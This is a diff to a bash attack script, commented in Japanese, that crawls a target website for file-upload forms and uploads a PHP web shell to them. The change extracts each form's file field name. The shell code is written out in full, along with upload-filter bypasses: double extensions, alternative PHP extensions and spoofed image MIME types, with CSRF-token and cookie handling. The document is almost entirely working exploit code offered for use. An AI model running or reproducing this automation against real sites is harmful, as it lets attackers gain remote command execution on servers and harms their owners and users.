@@ -19,6 +19,7 @@ if [ ! -f "$DISCOVERED_URLS" ]; then
     crawl_site
 fi
 
+# "エンドポイント|フィールド名" の組で保持する（フォームごとにfile input の name は異なる: file, csv など）
 UPLOAD_ENDPOINTS=()
 log "Step2: アップロード系フォームを探索..."
 while IFS= read -r path; do
@@ -26,19 +27,21 @@ while IFS= read -r path; do
     # multipart/form-data または type=file を持つフォームを探す
     HAS_FILE=$(echo "$BODY" | grep -ciE "type=[\"']?file[\"']?|enctype=[\"']?multipart")
     if [ "$HAS_FILE" -gt 0 ]; then
-        ACTION=$(echo "$BODY" | grep -oP 'action="\K/[^"]+' | head -1)
-        ok "ファイルアップロードフォーム発見: $path (action=$ACTION)"
-        [ -n "$ACTION" ] && UPLOAD_ENDPOINTS+=("$ACTION") || UPLOAD_ENDPOINTS+=("$path")
+        ACTION=$(echo "$BODY" | grep -oP 'action="\K[^"]+' | strip_origin | head -1)
+        FIELD=$(echo "$BODY" | grep -oP '<input[^>]+type="file"[^>]+name="\K[^"]+' | head -1)
+        [ -z "$FIELD" ] && FIELD="file"
+        ok "ファイルアップロードフォーム発見: $path (action=$ACTION field=$FIELD)"
+        [ -n "$ACTION" ] && UPLOAD_ENDPOINTS+=("$ACTION|$FIELD") || UPLOAD_ENDPOINTS+=("$path|$FIELD")
     fi
     sleep 0.1
 done < <(head -40 "$DISCOVERED_URLS" 2>/dev/null)
 sleep_delay
 
-# フォームのactionからも探す
+# フォームのactionからも探す（フィールド名は不明なのでデフォルト file）
 UPLOAD_FORMS=$(find_forms_matching "(upload|file|attach|import)")
 for action in $UPLOAD_FORMS; do
     ok "アップロード系フォーム発見: $action"
-    UPLOAD_ENDPOINTS+=("$action")
+    UPLOAD_ENDPOINTS+=("$action|file")
 done
 
 # クロールで見つからなければよくあるパスを試す
@@ -50,7 +53,7 @@ if [ ${#UPLOAD_ENDPOINTS[@]} -eq 0 ]; then
             -c "$COOKIE_JAR" -b "$COOKIE_JAR" "$BASE_URL$path")
         if [ "$CODE" != "404" ] && [ "$CODE" != "000" ]; then
             ok "アップロードパス候補: $path (HTTP $CODE)"
-            UPLOAD_ENDPOINTS+=("$path")
+            UPLOAD_ENDPOINTS+=("$path|file")
         fi
         sleep 0.2
     done
@@ -60,8 +63,10 @@ sleep_delay
 # Step3: 発見したエンドポイントにウェブシェルをアップロード
 WEBSHELL='<?php system($_GET["cmd"]); ?>'
 
-for endpoint in $(printf '%s\n' "${UPLOAD_ENDPOINTS[@]}" | sort -u | head -3); do
-    log "アップロード対象: $endpoint"
+for entry in $(printf '%s\n' "${UPLOAD_ENDPOINTS[@]}" | sort -u | head -3); do
+    endpoint=$(echo "$entry" | cut -d'|' -f1)
+    field=$(echo "$entry" | cut -d'|' -f2)
+    log "アップロード対象: $endpoint (field=$field)"
 
     # まず正常なテキストファイルでCSRFトークンを確認しながら動作確認
     CSRF=$(get_csrf "$(echo "$endpoint" | sed 's|/upload||; s|/files.*||')/")
@@ -73,7 +78,7 @@ for endpoint in $(printf '%s\n' "${UPLOAD_ENDPOINTS[@]}" | sort -u | head -3); d
         -c "$COOKIE_JAR" -b "$COOKIE_JAR" \
         -X POST "$BASE_URL$endpoint" \
         -F "_token=$CSRF" \
-        -F "file=@/tmp/test_upload.txt;type=text/plain")
+        -F "${field}=@/tmp/test_upload.txt;type=text/plain")
     ok "テキストアップロード: HTTP $NORMAL_CODE"
     sleep_delay
 
@@ -85,7 +90,7 @@ for endpoint in $(printf '%s\n' "${UPLOAD_ENDPOINTS[@]}" | sort -u | head -3); d
         -c "$COOKIE_JAR" -b "$COOKIE_JAR" \
         -X POST "$BASE_URL$endpoint" \
         -F "_token=$CSRF" \
-        -F "file=@/tmp/shell.php;type=application/x-php")
+        -F "${field}=@/tmp/shell.php;type=application/x-php")
     ok "PHPウェブシェルアップロード完了"
 
     # アップロードされたファイルのパスを応答から探す
@@ -105,7 +110,7 @@ for endpoint in $(printf '%s\n' "${UPLOAD_ENDPOINTS[@]}" | sort -u | head -3); d
         -c "$COOKIE_JAR" -b "$COOKIE_JAR" \
         -X POST "$BASE_URL$endpoint" \
         -F "_token=$CSRF" \
-        -F "file=@/tmp/shell.php.jpg;type=image/jpeg"
+        -F "${field}=@/tmp/shell.php.jpg;type=image/jpeg"
     ok "二重拡張子アップロード完了"
 
     # .phtml / .php5 などの代替拡張子
@@ -116,7 +121,7 @@ for endpoint in $(printf '%s\n' "${UPLOAD_ENDPOINTS[@]}" | sort -u | head -3); d
             -c "$COOKIE_JAR" -b "$COOKIE_JAR" \
             -X POST "$BASE_URL$endpoint" \
             -F "_token=$CSRF" \
-            -F "file=@/tmp/shell.$ext;type=image/jpeg"
+            -F "${field}=@/tmp/shell.$ext;type=image/jpeg"
         ok "代替拡張子 .$ext アップロード完了"
         sleep 0.3
     done
